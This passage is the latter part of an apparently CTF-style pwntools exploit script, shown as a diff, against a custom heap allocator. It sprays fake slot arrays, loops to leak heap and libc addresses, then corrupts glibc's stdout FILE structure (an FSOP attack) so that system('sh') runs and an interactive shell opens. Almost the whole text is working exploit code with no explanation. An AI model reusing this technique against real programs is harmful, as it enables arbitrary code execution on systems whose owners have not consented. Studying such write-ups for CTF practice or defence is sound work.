+    payload += p64(0x5) # this will stop the for loops from looping thru
+for i in range(0x50000, 0x50000+fake_slots_spray):
+    alloc(spray_size, i, payload)
+
+# create our libc leak
+for i in range(0x30100, 0x30100+0x10):
+    alloc(0x1c0, i, b"libc leak")
+for i in range(0x30200, 0x30200+0x10):
+    alloc(0x1c0, i, b"padding")
+
+for i in range(0x30100, 0x30100+0x10):
+    free(i)
+
+# now that we've placed the fake slots array
+# we can go ahead and free a child of the victim node
+# which will convert victim to TBP_NODE | TBP_EMPTY
+free(0x40068)
+
+# target 0x1c0 tree (which we know address of) to find new top_chunk addr
+heap_leak -= 0x10000
+while True:
+    heap_leak += 0x1000
+    target_read = heap_leak + 0x2ccd1f0 - 0x10 # leak slots ptr from 2nd node of 0x1c0 tree
+    val = target_read
+    payload = b""
+    for i in range(0x1d):
+        payload += p64(val | 0x6)
+        payload += p64(0x5) # this will stop the for loops from looping thru
+    for i in range(0x50000, 0x50000+fake_slots_spray):
+        edit(i, payload)
+
+    hehe_idx = 0xdead
+    alloc(0x1e0, hehe_idx, b"\x30", sendline=False)
+    view(0xdead)
+    out = p.recvline()[:-1].ljust(8, b"\x00")
+    if len(out) != 8:
+        if b"first" in out:
+            # we hit the weird indexing bug, retry
+            print("hit indexing bug, retry")
+            exit()
+        continue
+    libc_leak_addr = u64(out) - 0x1af0
+
+    # miss, retry
+    if libc_leak_addr == -0x19e0:
+        continue
+
+    print(f"{hex(libc_leak_addr) = }")
+
+    # the valid libc_leak_addr should be in the form 0xXXXXdeXXXXXX
+    if (libc_leak_addr >> 24) & 0xff != 0xde:
+        continue
+
+    break
+
+# target unsorted bin
+# -0x10: tbp chunk metadata
+# -0x08: tbp chunk metadata
+#  0x00: 0x0
+#  0x08: 0x1a11
+#  0x10: libc leak
+#  0x18: libc leak
+while True:
+    libc_leak_addr += 0x10
+    target_read = libc_leak_addr - 0x20 # later we need to re-write the size field
+    val = target_read
+    payload = b""
+    for i in range(0x1d):
+        payload += p64((val + 0*0x1000) | 0x6)
+        payload += p64(0x5) # this will stop the for loops from looping thru
+    for i in range(0x50000, 0x50000+fake_slots_spray):
+        edit(i, payload)
+
+    hehe_idx = 0xdead
+    alloc(0x1e0, hehe_idx, b"a"*0x10, sendline=False)
+    view(0xdead)
+    out = p.recvline()[0x10:-1].ljust(8, b"\x00")
+    libc_leak = u64(out)
+    print(f"{hex(libc_leak) = }")
+
+    if libc_leak == 0:
+        # missed, retry
+        # payload = b"\x00"*0x10
+        # edit(0xdead, payload, sendline=False)
+        continue
+
+    libc.address = libc_leak - 0x212ac8
+    print(f"{hex(libc.address) = }")
+    break
+
+payload = flat(0x0, 0x1a11)
+edit(0xdead, payload, sendline=False)
+
+target_write = libc.sym._IO_2_1_stdout_ - 0x10
+val = target_write
+payload = b""
+for i in range(0x1d):
+    payload += p64((val + 0*0x1000) | 0x6)
+    payload += p64(0x5) # this will stop the for loops from looping thru
+for i in range(0x50000, 0x50000+fake_slots_spray):
+    edit(i, payload)
+
+# fsop and win
+hehe_idx = 0xdead
+payload = flat({
+    # _IO_file_plus
+    0x00: b"  sh",
+    0x20: 0x0,
+    0x28: 0x1,
+    0x88: libc.sym._IO_stdfile_1_lock,
+    0xa0: libc.sym._IO_2_1_stdout_-0x10,
+    0xc0: 0x0,
+    0xd8: libc.sym._IO_wfile_jumps-0x20,
+
+    # _wide_data (shifted to fit in file)
+    0x18 - 0x10: 0x0,
+    0x30 - 0x10: 0x0, # actually redundant - 0x20 is already set
+    0xe0 - 0x10: libc.sym._IO_2_1_stdout_,
+
+    # _wide_vtable
+    0x68: libc.sym.system
+}, filler=b"\x00")
+alloc(0x1e0, hehe_idx, payload)
+
+p.interactive()
+```
